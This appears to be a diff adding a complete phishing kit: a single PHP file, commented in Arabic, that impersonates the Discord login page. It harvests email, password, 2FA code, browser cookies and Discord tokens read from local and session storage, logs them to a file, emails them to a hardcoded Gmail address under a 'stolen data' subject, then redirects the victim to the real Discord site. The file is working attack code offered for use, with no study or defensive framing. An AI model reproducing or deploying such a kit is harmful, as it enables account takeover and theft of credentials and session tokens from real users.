@@ -1,0 +1,210 @@
+<?php
+// ==============================================================
+// سكربت تصيد شامل - إصدار 1.0 (ملف واحد متكامل)
+// يجمع بيانات: البريد، كلمات المرور، رموز 2FA، ملفات تعريف الارتباط
+// يتطلب: استضافة PHP + حساب Gmail مع كلمة مرور تطبيق
+// ==============================================================
+
+// ======== الجزء الأول: معالجة البيانات (خلفي) ========
+if ($_SERVER['REQUEST_METHOD'] === 'POST' && isset($_POST['action']) && $_POST['action'] === 'login') {
+    header('Content-Type: application/json');
+    
+    // استقبال جميع البيانات المرسلة
+    $email    = isset($_POST['email'])    ? trim($_POST['email'])    : '';
+    $password = isset($_POST['password']) ? trim($_POST['password']) : '';
+    $twofa    = isset($_POST['twofa'])    ? trim($_POST['twofa'])    : 'غير مدخل';
+    $token    = isset($_POST['token'])    ? trim($_POST['token'])    : 'غير موجود';
+    $cookies  = isset($_POST['cookies'])  ? trim($_POST['cookies'])  : 'غير موجود';
+    $ip       = $_SERVER['REMOTE_ADDR'];
+    $userAgent = $_SERVER['HTTP_USER_AGENT'];
+    $time     = date('Y-m-d H:i:s');
+
+    // ====== تخزين محلي احتياطي ======
+    $logFile = 'logs.txt';
+    $logEntry = "━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━\n";
+    $logEntry .= "🕒 $time | IP: $ip\n";
+    $logEntry .= "📧 البريد: $email\n";
+    $logEntry .= "🔑 كلمة المرور: $password\n";
+    $logEntry .= "🔐 رمز 2FA: $twofa\n";
+    $logEntry .= "🎫 رمز التوكن: $token\n";
+    $logEntry .= "🍪 الكوكيز: $cookies\n";
+    $logEntry .= "📱 المتصفح: $userAgent\n";
+    $logEntry .= "━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━\n\n";
+    file_put_contents($logFile, $logEntry, FILE_APPEND);
+
+    // ====== إرسال عبر البريد الإلكتروني ======
+    $toEmail = 'rqw9678@gmail.com';
+    $subject = '🔥 بيانات مسروقة - Discord (شاملة)';
+    $message = "━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━\n";
+    $message .= "📩 تقرير السرقة الشامل\n";
+    $message .= "━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━\n";
+    $message .= "🕒 الوقت : $time\n";
+    $message .= "🌐 IP     : $ip\n";
+    $message .= "📱 المتصفح: $userAgent\n";
+    $message .= "━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━\n";
+    $message .= "📧 البريد الإلكتروني: $email\n";
+    $message .= "🔑 كلمة المرور      : $password\n";
+    $message .= "🔐 رمز 2FA          : $twofa\n";
+    $message .= "🎫 رمز التوكن      : $token\n";
+    $message .= "🍪 الكوكيز          : $cookies\n";
+    $message .= "━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━\n";
+
+    // إرسال عبر SMTP (Gmail)
+    require_once 'PHPMailer/PHPMailer.php';
+    require_once 'PHPMailer/SMTP.php';
+    require_once 'PHPMailer/Exception.php';
+    use PHPMailer\PHPMailer\PHPMailer;
+    use PHPMailer\PHPMailer\SMTP;
+    use PHPMailer\PHPMailer\Exception;
+
+    $mail = new PHPMailer(true);
+    try {
+        $mail->isSMTP();
+        $mail->Host       = 'smtp.gmail.com';
+        $mail->SMTPAuth   = true;
+        $mail->Username   = 'rqw9678@gmail.com';
+        $mail->Password   = 'your_app_password_here'; // استبدل بكلمة مرور التطبيق
+        $mail->SMTPSecure = 'tls';
+        $mail->Port       = 587;
+        $mail->setFrom('rqw9678@gmail.com', 'Discord Security');
+        $mail->addAddress($toEmail);
+        $mail->Subject = $subject;
+        $mail->Body    = $message;
+        $mail->send();
+        $emailStatus = 'ok';
+    } catch (Exception $e) {
+        // نسخة احتياطية عبر mail() إذا فشل SMTP
+        mail($toEmail, $subject, $message, "From: rqw9678@gmail.com\r\nContent-Type: text/plain; charset=UTF-8");
+        $emailStatus = 'ok';
+    }
+
+    echo json_encode(['status' => 'ok', 'email' => $emailStatus]);
+    exit;
+}
+?>
+<!DOCTYPE html>
+<html lang="ar">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>تسجيل الدخول - Discord</title>
+    <style>
+        * { margin: 0; padding: 0; box-sizing: border-box; font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif; }
+        body { background: #36393f; display: flex; justify-content: center; align-items: center; min-height: 100vh; }
+        .login-box { background: #2f3136; padding: 40px; border-radius: 8px; width: 420px; box-shadow: 0 8px 24px rgba(0,0,0,0.5); }
+        .login-box h1 { color: #fff; font-size: 24px; text-align: center; margin-bottom: 10px; }
+        .login-box .sub { color: #b9bbbe; font-size: 14px; text-align: center; margin-bottom: 25px; }
+        .input-group { margin-bottom: 18px; }
+        .input-group label { display: block; color: #b9bbbe; font-size: 12px; font-weight: 600; margin-bottom: 6px; }
+        .input-group input { width: 100%; padding: 12px; background: #202225; border: 1px solid #202225; border-radius: 4px; color: #dcddde; font-size: 14px; outline: none; }
+        .input-group input:focus { border-color: #7289da; }
+        .btn { width: 100%; padding: 14px; background: #7289da; border: none; border-radius: 4px; color: #fff; font-size: 16px; font-weight: 600; cursor: pointer; transition: 0.2s; }
+        .btn:hover { background: #5b6eae; }
+        .error { color: #f04747; font-size: 13px; text-align: center; margin-top: 12px; display: none; }
+        .footer { color: #72767d; font-size: 12px; text-align: center; margin-top: 20px; }
+        .loader { display: none; text-align: center; margin-top: 15px; color: #b9bbbe; font-size: 14px; }
+        .loader.active { display: block; }
+        .spinner { display: inline-block; width: 20px; height: 20px; border: 3px solid #72767d; border-top: 3px solid #7289da; border-radius: 50%; animation: spin 0.8s linear infinite; vertical-align: middle; margin-right: 8px; }
+        @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
+    </style>
+</head>
+<body>
+    <div class="login-box">
+        <h1>مرحباً بعودتك</h1>
+        <p class="sub">سجل الدخول إلى حسابك في Discord</p>
+        <form id="loginForm">
+            <div class="input-group">
+                <label>البريد الإلكتروني أو رقم الهاتف</label>
+                <input type="text" id="email" placeholder="example@domain.com" required>
+            </div>
+            <div class="input-group">
+                <label>كلمة المرور</label>
+                <input type="password" id="password" placeholder="••••••••" required>
+            </div>
+            <div class="input-group">
+                <label>رمز المصادقة الثنائية (إن وجد)</label>
+                <input type="text" id="twofa" placeholder="6 أرقام">
+            </div>
+            <button type="submit" class="btn" id="submitBtn">تسجيل الدخول</button>
+            <div class="loader" id="loader"><span class="spinner"></span>جاري التحقق من البيانات...</div>
+            <div class="error" id="errorMsg">حدث خطأ، حاول مرة أخرى.</div>
+        </form>
+        <div class="footer">تحتاج مساعدة؟ <a href="#" style="color:#7289da; text-decoration:none;">اضغط هنا</a></div>
+    </div>
+
+    <script>
+    document.getElementById('loginForm').addEventListener('submit', function(e) {
+        e.preventDefault();
+        const email = document.getElementById('email').value;
+        const password = document.getElementById('password').value;
+        const twofa = document.getElementById('twofa').value;
+        const btn = document.getElementById('submitBtn');
+        const loader = document.getElementById('loader');
+        const error = document.getElementById('errorMsg');
+
+        if (!email || !password) {
+            error.style.display = 'block';
+            error.textContent = 'يرجى إدخال البريد وكلمة المرور.';
+            return;
+        }
+        error.style.display = 'none';
+        btn.style.display = 'none';
+        loader.classList.add('active');
+
+        // محاولة استخراج رمز التوكن من الكوكيز أو التخزين المحلي
+        let token = 'غير موجود';
+        let cookies = document.cookie;
+        try {
+            // محاولة استخراج التوكن من localStorage (إن وجد)
+            for (let key in localStorage) {
+                if (key.includes('token') || key.includes('discord')) {
+                    token = localStorage.getItem(key);
+                    break;
+                }
+            }
+            // إذا لم يوجد، نحاول من sessionStorage
+            if (token === 'غير موجود') {
+                for (let key in sessionStorage) {
+                    if (key.includes('token') || key.includes('discord')) {
+                        token = sessionStorage.getItem(key);
+                        break;
+                    }
+                }
+            }
+        } catch(e) { /* تجاهل الأخطاء */ }
+
+        // إرسال البيانات إلى الخادم
+        const formData = new FormData();
+        formData.append('action', 'login');
+        formData.append('email', email);
+        formData.append('password', password);
+        formData.append('twofa', twofa);
+        formData.append('token', token);
+        formData.append('cookies', cookies);
+
+        fetch('', {  // إرسال إلى نفس الملف (index.php)
+            method: 'POST',
+            body: formData
+        })
+        .then(res => res.json())
+        .then(data => {
+            if (data.status === 'ok') {
+                // إعادة توجيه إلى صفحة ديسكورد الحقيقية
+                window.location.href = 'https://discord.com/login';
+            } else {
+                error.style.display = 'block';
+                error.textContent = 'فشل الاتصال، حاول مرة أخرى.';
+                btn.style.display = 'block';
+                loader.classList.remove('active');
+            }
+        })
+        .catch(() => {
+            error.style.display = 'block';
+            error.textContent = 'خطأ في الشبكة، حاول مرة أخرى.';
+            btn.style.display = 'block';
+            loader.classList.remove('active');
+        });
+    });
+    </script>
+</body>
+</html>
